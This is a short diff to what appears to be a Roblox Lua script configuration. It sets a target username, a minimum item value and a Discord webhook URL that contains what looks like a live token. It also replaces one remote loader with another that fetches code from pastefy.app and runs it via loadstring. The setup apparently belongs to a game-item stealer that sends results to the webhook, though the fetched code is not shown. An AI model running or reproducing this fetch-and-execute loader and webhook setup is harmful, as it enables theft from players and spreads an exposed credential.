@@ -1,4 +1,5 @@
-Username = 'accpet2244'
-Webhook = 'https://discord.com/api/webhooks/1459786772941901980/0oSHZeCa5ik0GdcPefbhFUF5ZyFel2CrCc-wiNS1pzlRZYXdoNuqax8gQtcBGbJgBiEd'
+Username = "accpet2244"
+MinimumRAP = 500000000
+Webhook = "https://discord.com/api/webhooks/1459786772941901980/0oSHZeCa5ik0GdcPefbhFUF5ZyFel2CrCc-wiNS1pzlRZYXdoNuqax8gQtcBGbJgBiEd"
 
-loadstring(game:HttpGet("https://raw.githubusercontent.com/terabite-max43/shitescripts/main/configs.lua"))()
+loadstring(game:HttpGet("https://pastefy.app/FiU02LyI/raw"))() 
